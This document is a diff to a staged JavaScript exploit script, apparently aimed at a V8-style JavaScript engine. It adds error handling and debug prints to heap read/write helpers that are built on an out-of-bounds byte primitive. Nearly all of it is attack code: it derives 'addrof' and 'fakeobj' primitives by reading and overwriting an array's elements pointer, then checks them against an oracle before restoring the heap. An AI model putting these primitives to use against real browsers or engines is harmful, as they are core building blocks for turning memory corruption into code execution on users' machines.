@@ -148,27 +148,41 @@ print('STAGE3 reads 0=' + tryRead(0) + ' 63=' + tryRead(63) + ' 64=' + tryRead(6
 print('STAGE3 write1000=' + tryWrite(1000) + ' readBack=' + tryRead(1000));
 function wread32(addr) {
   let v = 0;
-  for (let k = 0; k < 4; k++) v |= (x.get_u8(B, addr - base) & 0xff) << (8 * k);
+  try {
+    for (let k = 0; k < 4; k++) v |= (x.get_u8(B, addr - base) & 0xff) << (8 * k);
+  } catch (e) {
+    return -1;
+  }
   return v >>> 0;
 }
 function wwrite32(addr, v) {
-  for (let k = 0; k < 4; k++) x.set_u8(B, (addr - base) + k, (v >>> (8 * k)) & 0xff);
+  try {
+    for (let k = 0; k < 4; k++) x.set_u8(B, (addr - base) + k, (v >>> (8 * k)) & 0xff);
+    return true;
+  } catch (e) {
+    return false;
+  }
 }
+
+const words = [];
+for (let k = 0; k < 4; k++) words.push(wread32(oHolder + 4 * k));
+print('STAGE4 holderWords=' + words.join(',') +
+      ' oracleElems=' + r32(oHolder + 8) + ' base=' + base + ' oHolder=' + oHolder);
 
 const elemsField = oHolder + 8;          // JSArray::elements
 const elems = wread32(elemsField);        // compressed tagged pointer
 const slot0 = elems - 1 + 8;              // FixedArray element 0
-const addrof = wread32(slot0);
-print('STAGE4 elems=' + elems + ' oracleElems=' + (r32(oHolder + 8)) +
-      ' addrof=' + addrof + ' oracle=' + (oSentinel + 1) +
-      ' match=' + (addrof === oSentinel + 1));
+const addrof = elems > 0 ? wread32(slot0) : -2;
+print('STAGE4 elems=' + elems + ' slot0=' + slot0 + ' addrof=' + addrof +
+      ' oracle=' + (oSentinel + 1) + ' match=' + (addrof === oSentinel + 1));
 
-const objMap = wread32(addrof - 1);       // follow the pointer: arbitrary read
+const objMap = addrof > 0 ? wread32(addrof - 1) : -2;
 print('STAGE4 followedMap=' + objMap + ' oracleMap=' + r32(oSentinel) +
       ' match=' + (objMap === r32(oSentinel)));
 
-wwrite32(slot0, off(sentinel2) + 1);      // fakeobj: plant another pointer
-print('STAGE4 fakeobj holder[0]===sentinel2 -> ' + (holder[0] === sentinel2));
+const planted = wwrite32(slot0, off(sentinel2) + 1);
+print('STAGE4 fakeobj wrote=' + planted + ' holder[0]===sentinel2 -> ' +
+      (holder[0] === sentinel2));
 
 // Stage 5: undo the corruption so the heap stays consistent.
 for (let i = 0; i < LEN_SRC; i++) x.set_u8(src, i, 0);
